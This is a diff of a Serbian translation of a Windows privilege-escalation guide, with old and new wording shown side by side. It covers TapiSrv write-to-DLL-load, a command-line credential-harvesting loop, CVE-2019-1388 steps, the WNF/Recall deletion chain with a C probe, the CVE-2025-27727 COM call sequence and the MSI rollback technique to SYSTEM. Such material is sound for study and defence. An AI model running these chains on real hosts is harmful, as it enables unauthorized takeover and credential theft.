+Servis Telephony (TapiSrv) u serverskom režimu izlaže `\\pipe\\tapsrv` (MS-TRP). Udaljeni autentifikovani klijent može da zloupotrebi putanju asinhronih događaja zasnovanu na mailslot mehanizmu kako bi `ClientAttach` pretvorio u proizvoljan **upis od 4 bajta** u bilo koju postojeću datoteku u koju `NETWORK SERVICE` može da piše, a zatim stekao administratorska prava za Telephony i učitao proizvoljnu DLL biblioteku u kontekstu servisa. Ceo postupak:
 
-- `ClientAttach` sa `pszDomainUser` postavljenim na postojeću putanju u koju može da se upisuje → servis je otvara preko `CreateFileW(..., OPEN_EXISTING)` i koristi je za asinhrone upise događaja.
-- Svaki događaj upisuje napadačevu kontrolisanu vrednost `InitContext` iz `Initialize` u taj handle. Registrujte line app pomoću `LRegisterRequestRecipient` (`Req_Func 61`), pokrenite `TRequestMakeCall` (`Req_Func 121`), preuzmite podatke pomoću `GetAsyncEvents` (`Req_Func 0`), a zatim je odregistrujte/isključite da biste ponovili determinističke upise.
-- Dodajte sebe u `[TapiAdministrators]` u `C:\Windows\TAPI\tsec.ini`, ponovo se povežite, a zatim pozovite `GetUIDllName` sa proizvoljnom putanjom DLL-a da biste izvršili `TSPI_providerUIIdentify` kao `NETWORK SERVICE`.
+- `ClientAttach` sa `pszDomainUser` postavljenim na postojeću putanju na koju je moguće pisati → servis je otvara pomoću `CreateFileW(..., OPEN_EXISTING)` i koristi je za upise asinhronih događaja.
+- Svaki događaj upisuje `InitContext`, koji napadač kontroliše, iz `Initialize` u taj handle. Registrujte aplikaciju za liniju pomoću `LRegisterRequestRecipient` (`Req_Func 61`), pokrenite `TRequestMakeCall` (`Req_Func 121`), preuzmite događaj pomoću `GetAsyncEvents` (`Req_Func 0`), a zatim poništite registraciju ili zaustavite aplikaciju da biste ponovili determinističke upise.
+- Dodajte sebe u `[TapiAdministrators]` u `C:\Windows\TAPI\tsec.ini`, ponovo se povežite, a zatim pozovite `GetUIDllName` sa proizvoljnom putanjom do DLL biblioteke da biste izvršili `TSPI_providerUIIdentify` kao `NETWORK SERVICE`.
 
 Više detalja:
 
@@ -2173,23 +2173,23 @@ Više detalja:
 telephony-tapsrv-arbitrary-dword-write-to-rce.md
 {{#endref}}
 
-## Razno
+## <span class="translation-source-anchor" id="misc"></span>Razno
 
-### Ekstenzije datoteka koje mogu da izvršavaju sadržaj u Windows-u
+### <span class="translation-source-anchor" id="ekstenzije-datoteka-koje-mogu-da-izvršavaju-sadržaj-u-windows-u"></span><span class="translation-source-anchor" id="file-extensions-that-could-execute-stuff-in-windows"></span>Ekstenzije datoteka koje mogu da pokrenu sadržaj u Windows-u
 
 Pogledajte stranicu **[https://filesec.io/](https://filesec.io/)**
 
-### Zloupotreba Protocol handler-a / ShellExecute preko Markdown renderera
+### <span class="translation-source-anchor" id="zloupotreba-protocol-handler-a--shellexecute-preko-markdown-renderera"></span><span class="translation-source-anchor" id="protocol-handler--shellexecute-abuse-via-markdown-renderers"></span>Zloupotreba rukovalaca protokola / ShellExecute putem Markdown renderera
 
-Markdown linkovi na koje se može kliknuti, a koji se prosleđuju funkciji `ShellExecuteExW`, mogu da pokrenu opasne URI handler-e (`file:`, `ms-appinstaller:` ili bilo koju registrovanu šemu) i izvrše datoteke pod kontrolom napadača kao trenutni korisnik. Pogledajte:
+Markdown linkovi na koje može da se klikne, a koji se prosleđuju funkciji `ShellExecuteExW`, mogu da aktiviraju opasne URI rukovaoce (`file:`, `ms-appinstaller:` ili bilo koju registrovanu šemu) i izvrše datoteke koje napadač kontroliše u kontekstu trenutnog korisnika. Pogledajte:
 
 {{#ref}}
 ../protocol-handler-shell-execute-abuse.md
 {{#endref}}
 
-### **Praćenje komandnih linija u potrazi za lozinkama**
+### <span class="translation-source-anchor" id="praćenje-komandnih-linija-u-potrazi-za-lozinkama"></span><span class="translation-source-anchor" id="monitoring-command-lines-for-passwords"></span>**Praćenje komandnih linija radi pronalaženja lozinki**
 
-Kada dobijete shell kao korisnik, možda postoje zakazani zadaci ili drugi procesi koji se izvršavaju i **prosleđuju akreditive u komandnoj liniji**. Skripta ispod beleži komandne linije procesa svake dve sekunde i upoređuje trenutno stanje sa prethodnim, prikazujući sve razlike.
+Kada dobijete shell sa pravima korisnika, možda postoje zakazani zadaci ili drugi procesi koji se izvršavaju i **prosleđuju akreditive u komandnoj liniji**. Skripta ispod beleži komandne linije procesa svake dve sekunde i poredi trenutno stanje sa prethodnim, prikazujući sve razlike.
 
 ```bash
 while($true)
@@ -2201,15 +2201,15 @@ while($true)
 }
 ```
 
-## Krađa lozinki iz procesa
+## <span class="translation-source-anchor" id="stealing-passwords-from-processes"></span>Krađa lozinki iz procesa
 
-## Od korisnika sa niskim privilegijama do NT\AUTHORITY SYSTEM (CVE-2019-1388) / UAC Bypass
+## <span class="translation-source-anchor" id="od-korisnika-sa-niskim-privilegijama-do-ntauthority-system-cve-2019-1388--uac-bypass"></span><span class="translation-source-anchor" id="from-low-priv-user-to-ntauthority-system-cve-2019-1388--uac-bypass"></span>Od korisnika sa niskim privilegijama do NT\AUTHORITY SYSTEM (CVE-2019-1388) / Zaobilaženje UAC-a
 
-Ako imate pristup grafičkom interfejsu (putem konzole ili RDP-a) i UAC je omogućen, u nekim verzijama Microsoft Windows-a moguće je pokrenuti terminal ili bilo koji drugi proces kao „NT\AUTHORITY SYSTEM“ iz naloga neprivilegovanog korisnika.
+Ako imate pristup grafičkom interfejsu (preko konzole ili RDP-a) i UAC je omogućen, u nekim verzijama Microsoft Windows-a moguće je pokrenuti terminal ili bilo koji drugi proces kao "NT\AUTHORITY SYSTEM" iz naloga korisnika bez privilegija.
 
-To omogućava eskalaciju privilegija i istovremeno zaobilaženje UAC-a pomoću iste ranjivosti. Pored toga, nije potrebno ništa instalirati, a binarnu datoteku koja se koristi tokom procesa potpisao je i izdao Microsoft.
+Ova ranjivost omogućava istovremeno povećanje privilegija i zaobilaženje UAC-a. Pored toga, nije potrebno ništa instalirati, a binarni fajl koji se koristi tokom postupka potpisao je i izdao Microsoft.
 
-Neki od pogođenih sistema su:
+Neki od pogođenih sistema su sledeći:
 
 ```
 SERVER
@@ -2233,7 +2233,7 @@ Windows 10 1703	15063	link NOT opened
 Windows 10 1709	16299	link NOT opened
 ```
 
-Da bi se iskoristila ova ranjivost, potrebno je izvršiti sledeće korake:
+Da bi se iskoristila ova ranjivost, neophodno je izvršiti sledeće korake:
 
 ```
 1) Right click on the HHUPD.EXE file and run it as Administrator.
@@ -2253,44 +2253,44 @@ Da bi se iskoristila ova ranjivost, potrebno je izvršiti sledeće korake:
 8) Remember to cancel setup and the UAC prompt to return to your desktop.
 ```
 
-Imate sve potrebne datoteke i informacije u sledećem GitHub repozitorijumu:
+Sve potrebne datoteke i informacije nalaze se u sledećem GitHub repozitorijumu:
 
 https://github.com/jas502n/CVE-2019-1388<sup>[[35]](#references)</sup>
 
-## Od Administrator Medium do High Integrity Level / UAC Bypass
+## <span class="translation-source-anchor" id="od-administrator-medium-do-high-integrity-level--uac-bypass"></span><span class="translation-source-anchor" id="from-administrator-medium-to-high-integrity-level--uac-bypass"></span>Od srednjeg do visokog nivoa integriteta administratora / zaobilaženje UAC-a
 
-Pročitajte ovo da biste **naučili o nivoima integriteta**:
+Pročitajte ovo da biste **saznali više o nivoima integriteta**:
 
 
 {{#ref}}
 integrity-levels.md
 {{#endref}}
 
-Zatim **pročitajte ovo da biste naučili o UAC-u i UAC bypass-ima:**
+Zatim **pročitajte ovo da biste saznali više o UAC-u i zaobilaženju UAC-a:**
 
 
 {{#ref}}
 ../authentication-credentials-uac-and-efs/uac-user-account-control.md
 {{#endref}}
 
-## Junction-i direktorijuma za otpremanje unutar direktorijuma koji se poslužuje
+## <span class="translation-source-anchor" id="junction-i-direktorijuma-za-otpremanje-unutar-direktorijuma-koji-se-poslužuje"></span><span class="translation-source-anchor" id="upload-directory-junctions-into-a-served-root"></span>Preusmeravanje direktorijuma za otpremanje pomoću NTFS spojeva u korenski direktorijum koji opslužuje veb-server
 
-Aplikacija može da kreira predvidljiv poddirektorijum za otpremanje, upiše u njega ime datoteke koje je dostavio pozivalac, a zatim obradi datoteku. Ako korisnik sa niskim privilegijama može da ukloni taj poddirektorijum i zameni ga NTFS junction-om pre upisa sa strane servera, upis može preko junction-a da završi u direktorijumu koji se poslužuje preko veba. Skripta postavljena tamo može da se izvrši kao identitet veb-servisa ako server izvršava tu vrstu datoteke. Ovo je granica proizvoljnog upisa specifična za aplikaciju; direktorijum za otpremanje sa dozvolom za upis ili postojeći junction sami po sebi to ne dokazuju.
+Aplikacija može da napravi poddirektorijum za otpremanje čije je ime predvidljivo, upiše u njega datoteku pod imenom koje zadaje pozivalac, a zatim obradi tu datoteku. Ako korisnik s malim privilegijama može da ukloni taj poddirektorijum i zameni ga NTFS spojem pre nego što server upiše datoteku, upis može da prati spoj do direktorijuma koji opslužuje veb-server. Skripta smeštena tamo može da se izvrši pod identitetom veb-servisa ako server izvršava datoteke tog tipa. Ovo je mogućnost proizvoljnog upisa specifična za aplikaciju; direktorijum za otpremanje u koji je moguć upis ili postojeći spoj sami po sebi to ne dokazuju.
 
-Proverite tačan način sastavljanja putanje i redosled događaja u obrađivaču otpremanja, efektivna prava korisnika za brisanje i kreiranje poddirektorijuma, efektivne ACL dozvole odredišta, da li proces koji vrši upis prati reparse points i da li veb-server izvršava datoteke u tom odredištu. Zasebno utvrdite identitete procesa koji vrši upis i veb-servera. Pasivna inventarizacija može da prikaže ACL dozvole direktorijuma i reparse metapodatke, ali ne može da utvrdi ponašanje obrađivača niti buduću zamenu junction-a. Ako se izvršavanje odvija pod nalogom servisnog naloga, pregledajte **stvarni token procesa** pre nego što razmotrite zasebnu putanju eskalacije privilegija tokena.
+Proverite tačan način formiranja putanje i trenutak upisa u rukovaocu otpremanjem, efektivne dozvole korisnika za brisanje i kreiranje u tom poddirektorijumu, efektivne ACL-ove odredišta, da li proces koji upisuje datoteku prati tačke preusmeravanja i da li veb-server izvršava datoteke na tom odredištu. Odvojeno potvrdite identitet procesa koji upisuje datoteku i identitet procesa veb-servera. Pasivno prikupljanje podataka može da pokaže ACL-ove direktorijuma i metapodatke o tačkama preusmeravanja, ali ne može da utvrdi ponašanje rukovaoca niti da li će do buduće zamene direktorijuma spojem doći. Ako se izvršavanje odvija pod servisnim nalogom, proverite **stvarni token procesa** pre nego što razmotrite bilo koji zaseban način iskorišćavanja privilegija tokena.
 
-## Čišćenje privilegovanog zakazanog zadatka pokrenuto preko WNF-a
+## <span class="translation-source-anchor" id="čišćenje-privilegovanog-zakazanog-zadatka-pokrenuto-preko-wnf-a"></span><span class="translation-source-anchor" id="wnf-triggered-privileged-scheduled-task-cleanup"></span>Čišćenje koje obavlja privilegovani zakazani zadatak pokrenut WNF-om
 
-Zakazani zadatak koji odbija ručno pokretanje i dalje može da izloži okidač dostupan korisniku bez privilegija. Prilikom provere privilegovanog zadatka, izvezite njegov XML i pregledajte **sve** okidače, kao i DACL zadatka, principal i akciju. Konkretno, `WnfStateChangeTrigger` navodi stanje Windows Notification Facility (WNF); ako trenutno stanje koje može da se obezbedi dozvoljava trenutnom korisniku da objavi ažuriranje, korisnik može indirektno da pokrene zadatak pod konfigurisanim identitetom, uprkos postavci `<AllowStartOnDemand>false</AllowStartOnDemand>`.<sup>[[43]](#references)</sup>
+Zakazani zadatak koji ne dozvoljava ručno pokretanje ipak može da ima okidač dostupan korisnicima bez privilegija. Kada proveravate privilegovani zadatak, izvezite njegov XML i pregledajte **sve** okidače, kao i DACL zadatka, njegov identitet za izvršavanje i radnju. Konkretno, `WnfStateChangeTrigger` označava stanje Windows Notification Facility (WNF); ako to stanje, na koje se primenjuju bezbednosne dozvole, dozvoljava trenutnom korisniku da objavi ažuriranje, korisnik može posredno da pokrene zadatak pod identitetom koji mu je dodeljen uprkos `<AllowStartOnDemand>false</AllowStartOnDemand>`.<sup>[[43]](#references)</sup>
 
-Na primer, zadatak Recall `\Microsoft\Windows\WindowsAI\Recall\PolicyConfiguration` pokretao se kao SYSTEM, prihvatao ažuriranja WNF stanja `7508BCA32C079E41` od standardnog korisnika, a zatim pregledao `%LOCALAPPDATA%\CoreAIPlatform.00\UKP\{GUID}` čak i kada je Recall bio onemogućen.<sup>[[43]](#references)</sup>
+Na primer, Recall zadatak `\Microsoft\Windows\WindowsAI\Recall\PolicyConfiguration` izvršavao se kao SYSTEM, prihvatao je ažuriranja WNF stanja `7508BCA32C079E41` od standardnog korisnika, a zatim proveravao `%LOCALAPPDATA%\CoreAIPlatform.00\UKP\{GUID}` čak i kada je Recall bio onemogućen.<sup>[[43]](#references)</sup>
 
 ```powershell
 schtasks /query /tn "<TASK>" /xml > task.xml
 Select-String -Path .\task.xml -Pattern 'WnfStateChangeTrigger|StateName|UserId|ClassId|AllowStartOnDemand'
 ```
 
-Da biste testirali dostupnost, razrešite `ZwUpdateWnfStateData` iz `ntdll.dll`, pošaljite prazno ažuriranje za osmobajtno ime stanja i uporedite status povratka sa podacima o poslednjem pokretanju zadatka ili aktivnošću u Procmon-u. Sledeća skraćena proba koristi niz bajtova iz primera Recall zadatka; zamenite ga bajtovima izvezenim za zadatak koji testirate.<sup>[[43]](#references)</sup>
+Da biste proverili dostupnost, razrešite `ZwUpdateWnfStateData` iz `ntdll.dll`, pošaljite prazno ažuriranje za naziv stanja od osam bajtova i uporedite povratni status sa podacima o poslednjem izvršavanju zadatka ili aktivnošću u Procmon-u. Sledeća skraćena proba koristi niz bajtova iz primera zadatka Recall; zamenite ga bajtovima izvezenim za zadatak koji se testira.<sup>[[43]](#references)</sup>
 
 ```c
 #include <windows.h>
@@ -2305,33 +2305,33 @@ int main(void) {
 }
 ```
 
-### Pretvaranje rekurzivnog čišćenja u privilegovano brisanje
+### <span class="translation-source-anchor" id="pretvaranje-rekurzivnog-čišćenja-u-privilegovano-brisanje"></span><span class="translation-source-anchor" id="turning-recursive-cleanup-into-privileged-deletion"></span>Pretvaranje rekurzivnog čišćenja u brisanje sa privilegijama
 
-Korisna primitiva nije samo okidač, već privilegovana rutina za čišćenje koja prihvata direktorijum pod kontrolom napadača. Pratite operaciju od enumeracije do konačne izmene: otkrivanje profila/sesija, deca izabrana pomoću džoker-znakova, `SHCreateItemFromParsingName` i `IFileOperation::DeleteItem` jaki su pokazatelji da će se prethodno proverena putanja kasnije rekurzivno obilaziti. Ako se potomci ne otvaraju relativno u odnosu na pouzdane ručke direktorijuma i ne proveravaju pre brisanja, napadač može da promeni razrešavanje putanje između enumeracije i upotrebe.<sup>[[43]](#references)</sup>
+Koristan mehanizam nije samo okidač, već rutina za čišćenje sa privilegijama koja prihvata direktorijum pod kontrolom napadača. Pratite operaciju od nabrajanja do konačne izmene: otkrivanje profila i sesija, izbor potomaka pomoću džoker-znaka, `SHCreateItemFromParsingName` i `IFileOperation::DeleteItem` snažni su pokazatelji da će se kroz prethodno proverenu putanju kasnije prolaziti rekurzivno. Ako se potomci ne otvaraju u odnosu na pouzdane deskriptore direktorijuma i ne proveravaju pre brisanja, napadač može da promeni razrešavanje putanje između nabrajanja i upotrebe.<sup>[[43]](#references)</sup>
 
-Uparite WNF okidač sa [oplock, junction i zamenom simboličke veze Object Manager-a](#from-folder-contents-delete-to-system-eop) opisanom ispod: oplock pauzira proces čišćenja nakon što izabere legitimno dete, dok se upisivi predak zamenjuje tako da se, kada se privilegovano brisanje nastavi, putanja razreši preko `\RPC Control` do zaštićene mete. U Recall lancu, ovo je omogućilo SYSTEM brisanje direktorijuma `C:\Config.Msi`, što je bilo potrebno za dokumentovanu tehniku MSI rollback-a.<sup>[[31]](#references)[[43]](#references)</sup>
+Uparite WNF okidač sa [zamenom pomoću oplock mehanizma, junction veze i simboličke veze Object Manager-a](#from-folder-contents-delete-to-system-eop) opisanom u nastavku: oplock zaustavlja rutinu za čišćenje nakon što izabere legitimnog potomka, dok se nadređeni direktorijum u koji se može pisati zamenjuje tako da nastavljeno brisanje sa privilegijama preko `\RPC Control` razrešava putanju do zaštićenog cilja. U lancu napada na Recall to je dovelo do brisanja `C:\Config.Msi` sa privilegijama naloga SYSTEM, što je bilo neophodno za dokumentovanu tehniku vraćanja MSI instalacije na prethodno stanje.<sup>[[31]](#references)[[43]](#references)</sup>
 
-### Ugnježdeni potomci zaobilaze površne ispravke reparse tačaka
+### <span class="translation-source-anchor" id="ugnježdeni-potomci-zaobilaze-površne-ispravke-reparse-tačaka"></span><span class="translation-source-anchor" id="nested-descendants-bypass-shallow-reparse-point-fixes"></span>Ugnježđeni potomci zaobilaze površne ispravke za reparse point
 
-Provera samo korena pod kontrolom napadača i njegovog neposrednog deteta ne obezbeđuje rekurzivno brisanje zasnovano na putanji. Ostavite te proverene objekte legitimnim, a zamenu junction/oplock premestite u dodatno dete ispod njih; `IFileOperation::DeleteItem` će na kraju stići do neproverenog potomka i pratiti njegovu novu metu. CVE-2026-20941 nastao je upravo zbog ove vrste nepotpune ispravke, nakon što je prva Recall zakrpa proveravala `UKP` i direktorijum sa GUID nazivom, ali je zadržala staru operaciju rekurzivnog brisanja.<sup>[[43]](#references)</sup>
+Provera samo korena pod kontrolom napadača i njegovog neposrednog potomka ne obezbeđuje rekurzivno brisanje zasnovano na putanjama. Ostavite te proverene objekte legitimnim, a zamenu pomoću junction veze i oplock mehanizma premestite u još jednog potomka ispod njih; `IFileOperation::DeleteItem` na kraju stiže do neproverenog potomka i prati njegov novi cilj. CVE-2026-20941 nastao je upravo zbog ove vrste nepotpune ispravke: prvi patch za Recall proveravao je `UKP` i direktorijum čije ime ima oblik GUID-a, ali je zadržao staru operaciju rekurzivnog brisanja.<sup>[[43]](#references)</sup>
 
-Bezbedan obrazac je da se **svaki potomak** otvori relativno u odnosu na već pouzdanu ručku direktorijuma, pribavi i proveri konačna razrešena putanja/objekat i primeni oznaka za brisanje na tu proverenu ručku. Nemojte proveriti prefiks, a zatim se vratiti rekurzivnom brisanju zasnovanom na putanji. Tokom pregleda zakrpe proverite i strukture na stvarnom mestu poziva: u ovom slučaju, ispitivanje tokom izvršavanja strukture `OBJECT_ATTRIBUTES` pri pozivu `NtCreateFile` pokazalo je da je `RootDirectory` različit od null i da je naziv relativan: `{GUID}\\secure_file.lock`. Time je opovrgnut obmanjujući izlaz dekompilatora koji je ukazivao na drugu primitivu `FILE_DELETE_ON_CLOSE`.<sup>[[43]](#references)</sup>
+Bezbedan obrazac je da se **svaki potomak** otvori u odnosu na već pouzdan deskriptor direktorijuma, da se pribavi i proveri konačno razrešena putanja ili objekat, pa da se nalog za brisanje primeni na taj provereni deskriptor. Nemojte proveriti prefiks pa se zatim vratiti na rekurzivno brisanje zasnovano na putanjama. Pri pregledu patch-a proverite i strukture na stvarnom mestu poziva: u ovom slučaju, pregled `OBJECT_ATTRIBUTES` tokom izvršavanja na `NtCreateFile` pokazao je da `RootDirectory` nije null i da je ime `{GUID}\\secure_file.lock` relativno, čime je opovrgnut obmanjujući izlaz dekompajlera koji je ukazivao na drugi mehanizam `FILE_DELETE_ON_CLOSE`.<sup>[[43]](#references)</sup>
 
-## Od proizvoljnog brisanja/pomeranja/preimenovanja direktorijuma do SYSTEM EoP
+## <span class="translation-source-anchor" id="od-proizvoljnog-brisanjapomeranjapreimenovanja-direktorijuma-do-system-eop"></span><span class="translation-source-anchor" id="from-arbitrary-folder-deletemoverename-to-system-eop"></span>Od proizvoljnog brisanja, premeštanja ili preimenovanja fascikle do eskalacije privilegija na SYSTEM
 
-Tehnika je opisana [**u ovoj objavi na blogu**](https://www.zerodayinitiative.com/blog/2022/3/16/abusing-arbitrary-file-deletes-to-escalate-privilege-and-other-great-tricks), a kod za eksploataciju je [**dostupan ovde**](https://github.com/thezdi/PoC/tree/main/FilesystemEoPs).<sup>[[31]](#references)[[32]](#references)</sup>
+Tehnika je opisana [**u ovom članku na blogu**](https://www.zerodayinitiative.com/blog/2022/3/16/abusing-arbitrary-file-deletes-to-escalate-privilege-and-other-great-tricks), a kod za eksploataciju je [**dostupan ovde**](https://github.com/thezdi/PoC/tree/main/FilesystemEoPs).<sup>[[31]](#references)[[32]](#references)</sup>
 
-Napad se u osnovi sastoji od zloupotrebe Windows Installer rollback funkcije kako bi se legitimne datoteke zamenile zlonamernim tokom procesa deinstalacije. Za to napadač mora da napravi **zlonamerni MSI instalacioni paket** koji će se upotrebiti za preuzimanje kontrole nad direktorijumom `C:\Config.Msi`. Windows Installer će taj direktorijum kasnije koristiti za skladištenje rollback datoteka tokom deinstalacije drugih MSI paketa, a te rollback datoteke biće izmenjene tako da sadrže zlonamerni payload.
+Napad se u osnovi sastoji od zloupotrebe funkcije za vraćanje na prethodno stanje u Windows Installer-u, kako bi se tokom deinstalacije legitimne datoteke zamenile zlonamernim. Za to napadač mora da napravi **zlonamerni MSI instalacioni paket** koji će se koristiti za preuzimanje kontrole nad fasciklom `C:\Config.Msi`. Windows Installer će kasnije tu fasciklu koristiti za čuvanje datoteka za vraćanje na prethodno stanje tokom deinstalacije drugih MSI paketa, pri čemu će te datoteke biti izmenjene tako da sadrže zlonamerni sadržaj.
 
-### Ubacivanje putanje za čišćenje u Windows Installer COM (CVE-2025-27727)
+### <span class="translation-source-anchor" id="ubacivanje-putanje-za-čišćenje-u-windows-installer-com-cve-2025-27727"></span><span class="translation-source-anchor" id="windows-installer-com-cleanup-path-injection-cve-2025-27727"></span>Umetanje putanje za čišćenje preko COM interfejsa Windows Installer-a (CVE-2025-27727)
 
-Klijent sa niskim privilegijama može da pristupi SYSTEM servisu `msiexec.exe` preko COM objekta `CMsiConfigurationManager` (CLSID/IID `{000C101C-0000-0000-C000-000000000046}`). Reverznim inženjeringom utvrđeno je da su relevantni pozivi `IMsiServer` metode `MsiBeginTransactionW` na pomeraju vtable-a `0xA0`, `SetEEUIDirectoryAndFilter` na `0xC8` i `CleanupTempPackages` na `0x50`. Ovi nazivi i pomeraji utvrđeni su reverznim inženjeringom i mogu da se razlikuju između verzija.<sup>[[41]](#references)</sup>
+Klijent sa niskim privilegijama može da pristupi servisu `msiexec.exe` koji radi kao SYSTEM preko COM objekta `CMsiConfigurationManager` (CLSID/IID `{000C101C-0000-0000-C000-000000000046}`). Obrnutim inženjeringom identifikovani su relevantni pozivi `IMsiServer`: `MsiBeginTransactionW` na pomeraju `0xA0` u vtable tabeli, `SetEEUIDirectoryAndFilter` na `0xC8` i `CleanupTempPackages` na `0x50`. Ovi nazivi i pomeraji utvrđeni su obrnutim inženjeringom i mogu se razlikovati između verzija.<sup>[[41]](#references)</sup>
 
-Za korisnika koji nije administrator, `SetEEUIDirectoryAndFilter` oponaša identitet pozivaoca samo dok otvara prosleđenu putanju sa zastavicama `DELETE`, `FILE_FLAG_BACKUP_SEMANTICS` i `FILE_FLAG_OPEN_REPARSE_POINT`. Time se potvrđuje da pozivalac može da obriše direktorijum i sprečava praćenje reparse tačke, ali se **ne** vezuje provereni objekat datoteke za kasnije čišćenje niti dokazuje da ga je kreirao Windows Installer.<sup>[[41]](#references)</sup>
+Za korisnika koji nije administrator, `SetEEUIDirectoryAndFilter` preuzima identitet pozivaoca samo dok otvara zadatu putanju pomoću `DELETE`, `FILE_FLAG_BACKUP_SEMANTICS` i `FILE_FLAG_OPEN_REPARSE_POINT`. Time se potvrđuje da pozivalac može da obriše direktorijum i izbegava se praćenje reparse point-a, ali se provereni objekat datoteke **ne** vezuje za kasnije čišćenje niti se potvrđuje da ga je kreirao Windows Installer.<sup>[[41]](#references)</sup>
 
-Nakon `MsiBeginTransactionW`, `SetEEUIDirectoryAndFilter` zakazuje putanju kao direktorijum, bez obzira na argument filtera koji je prosledio pozivalac. Servis upisuje imenovanu vrednost `REG_DWORD` pod `HKLM\Software\Microsoft\Windows\CurrentVersion\Installer\TempPackages`: ime vrednosti je putanja pod kontrolom pozivaoca, a podatak `0x00000002` predstavlja zastavicu za direktorijum. `CleanupTempPackages(NULL, FALSE)` zatim neposredno pokreće čišćenje. Njegov radnik sa povišenim privilegijama enumeriše vrednosti registra i prosleđuje stavke direktorijuma rekurzivnoj funkciji `FDeleteFolder`, bez provere porekla putanje. Ako uobičajeno uklanjanje ne uspe, kod poziva i `LockdownPath`, uklanja atribute datoteke i ponavlja pokušaj.<sup>[[41]](#references)</sup>
+Nakon `MsiBeginTransactionW`, `SetEEUIDirectoryAndFilter` zakazuje čišćenje putanje kao fascikle bez obzira na argument filtera koji je prosledio pozivalac. Servis upisuje imenovanu vrednost `REG_DWORD` pod `HKLM\Software\Microsoft\Windows\CurrentVersion\Installer\TempPackages`: naziv vrednosti je putanja pod kontrolom pozivaoca, a podatak `0x00000002` je oznaka fascikle. `CleanupTempPackages(NULL, FALSE)` zatim neposredno započinje čišćenje. Njegov proces koji radi sa povišenim privilegijama nabraja vrednosti u registru i prosleđuje stavke koje predstavljaju fascikle rekurzivnoj funkciji `FDeleteFolder` bez provere porekla putanje. Ako uobičajeno uklanjanje ne uspe, kod takođe poziva `LockdownPath`, briše atribute datoteke i pokušava ponovo.<sup>[[41]](#references)</sup>
 
-Minimalni redosled poziva utvrđen u `msi.dll` je:<sup>[[41]](#references)</sup>
+Minimalni redosled poziva rekonstruisan iz `msi.dll` jeste:<sup>[[41]](#references)</sup>
 
 ```c
 CreateDirectoryW(L"C:\\Config.Msi", NULL);
@@ -2345,96 +2345,96 @@ server->SetEEUIDirectoryAndFilter(L"C:\\Config.Msi", 0);
 server->CleanupTempPackages(NULL, FALSE);
 ```
 
-Korisna primitiva je ponovna upotreba putanje, a ne preusmeravanje pomoću junction-a. Registrujte napadački kreiranu putanju `C:\Config.Msi`, uklonite je i sačekajte da Windows Installer kasnije ponovo kreira istu putanju sa zaštićenim rollback podacima. Čišćenje veruje zastarelom imenu `TempPackages` i briše novi direktorijum kao SYSTEM. Time se zaobilazi predviđena granica koju obezbeđuju `FILE_FLAG_OPEN_REPARSE_POINT` i mitigacija za poverenje u preusmeravanje, jer nije potrebna reparse tačka.<sup>[[41]](#references)</sup>
+Korisna mogućnost ovde je ponovna upotreba putanje, a ne preusmeravanje pomoću junction-a. Registrujte `C:\Config.Msi` koji je kreirao napadač, uklonite ga i pustite da Windows Installer kasnije ponovo napravi direktorijum na istoj putanji, sa zaštićenim podacima za rollback. Postupak čišćenja veruje zastarelom imenu `TempPackages` i briše novi direktorijum kao SYSTEM. Time se zaobilazi predviđena zaštitna granica zasnovana na `FILE_FLAG_OPEN_REPARSE_POINT` i proveri pouzdanosti preusmeravanja, jer reparse point nije potreban.<sup>[[41]](#references)</sup>
 
-Ova primitiva za brisanje uklapa se u rollback lanac ispod: sačuvajte zaseban zapis `Installer\Folders`, obrišite zaštićeni `C:\Config.Msi`, ponovo ga kreirajte sa NULL DACL-om i zadržite handle sa dozvolom `WRITE_DAC` otvorenim pre nego što installer ojača DACL. Unapred otvoreni handle može da vrati permisivni DACL pomoću `NtSetSecurityObject`, nakon čega se generisani `.rbs` može zameniti pre nastavka rollback-a.<sup>[[41]](#references)</sup>
+Ova mogućnost brisanja uklapa se u lanac rollback-a opisan u nastavku: sačuvajte zaseban zapis `Installer\Folders`, izbrišite zaštićeni `C:\Config.Msi`, ponovo ga napravite sa NULL DACL-om i zadržite handle kojem je dodeljen `WRITE_DAC` pre nego što instalacioni program pooštri DACL. Prethodno otvoreni handle može da vrati permisivan DACL pomoću `NtSetSecurityObject`, nakon čega generisani `.rbs` može da se zameni pre nastavka rollback-a.<sup>[[41]](#references)</sup>
 
-Microsoft je ispravio putanju tako što je sprečio `CMsiTransaction::SetEEUIDirectoryAndFilter` da poziva `ScheduleFileOrFolderDelete` kada je omogućena nova feature gate opcija. COM poziv i dalje može da vrati uspeh, ali više ne dodaje napadački kontrolisanu putanju u `TempPackages`. Instalirajte bezbednosna ažuriranja za Windows iz aprila 2025. umesto da uspešan povratak metode koristite kao test zakrpe.<sup>[[41]](#references)[[42]](#references)</sup>
+Microsoft je ispravio ovu putanju tako što je sprečio `CMsiTransaction::SetEEUIDirectoryAndFilter` da pozove `ScheduleFileOrFolderDelete` kada je nova kontrola funkcionalnosti omogućena. COM poziv i dalje može da prijavi uspeh, ali više ne upisuje putanju koju kontroliše napadač u `TempPackages`. Primenite bezbednosna ažuriranja za Windows iz aprila 2025. umesto da uspešan povratak metode koristite kao proveru da li je zakrpa instalirana.<sup>[[41]](#references)[[42]](#references)</sup>
 
-Sažetak tehnike:
+Sažeti postupak je sledeći:
 
-1. **Faza 1 – Priprema za hijack (ostavite `C:\Config.Msi` praznim)**
+1. **Faza 1 – Priprema za preuzimanje kontrole (ostavite `C:\Config.Msi` praznim)**
 
 - Korak 1: Instalirajte MSI
-    - Kreirajte `.msi` koji instalira bezopasnu datoteku (npr. `dummy.txt`) u direktorijum u koji može da se upisuje (`TARGETDIR`).
-    - Označite installer kao **"UAC Compliant"**, tako da ga može pokrenuti **korisnik koji nije administrator**.
-    - Ostavite otvoren **handle** ka datoteci nakon instalacije.
+    - Napravite `.msi` koji instalira bezopasnu datoteku (npr. `dummy.txt`) u fasciklu u koju se može pisati (`TARGETDIR`).
+    - Označite instalacioni program kao **„UAC kompatibilan“**, tako da ga može pokrenuti **korisnik bez administratorskih prava**.
+    - Posle instalacije zadržite otvoren **handle** datoteke.
 
-- Korak 2: Pokrenite deinstalaciju
+- Korak 2: Započnite deinstalaciju
     - Deinstalirajte isti `.msi`.
-    - Proces deinstalacije počinje da premešta datoteke u `C:\Config.Msi` i da ih preimenuje u `.rbf` datoteke (rollback rezervne kopije).
-    - **Anketirajte otvoreni handle** pomoću `GetFinalPathNameByHandle` da biste otkrili kada datoteka postane `C:\Config.Msi\<random>.rbf`.
+    - Proces deinstalacije počinje da premešta datoteke u `C:\Config.Msi` i da ih preimenuje u datoteke `.rbf` (rezervne kopije za rollback).
